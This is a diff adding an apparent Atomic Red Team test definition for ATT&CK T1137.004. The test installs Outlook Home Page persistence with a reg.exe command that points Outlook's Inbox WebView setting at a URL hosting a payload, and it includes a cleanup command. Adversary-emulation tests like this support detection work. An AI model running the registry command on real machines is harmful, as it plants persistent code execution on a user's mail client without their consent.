@@ -1,0 +1,34 @@
+technique_id: T1137.004
+name: 'Office Application Startup: Outlook Home Page'
+platform: windows
+tests:
+- name: Install Outlook Home Page Persistence
+  description: 'This test simulates persistence being added to a host via the Outlook
+    Home Page functionality. This causes Outlook to retrieve URL containing a malicious
+    payload every time the targeted folder is viewed.
+
+
+    Triggering the payload requires manually opening Outlook and viewing the targetted
+    folder (e.g. Inbox).'
+  command: 'reg.exe add HKCU\Software\Microsoft\Office\#{outlook_version}\Outlook\WebView\#{outlook_folder}
+    /v URL /t REG_SZ /d #{url} /f
+
+    '
+  cleanup: 'reg.exe delete HKCU\Software\Microsoft\Office\#{outlook_version}\Outlook\WebView\#{outlook_folder}
+    /v URL /f >nul 2>&1
+
+    '
+  input_arguments:
+    url:
+      description: URL to Outlook Home Page containing the payload to execute (can
+        be local file:// or remote https://)
+      type: string
+      default: file://PathToAtomicsFolder\T1137.004\src\T1137.004.html
+    outlook_version:
+      description: Version of Outlook that is installed
+      type: float
+      default: '16.0'
+    outlook_folder:
+      description: Name of the Outlook folder to modify the homepage setting for
+      type: string
+      default: Inbox
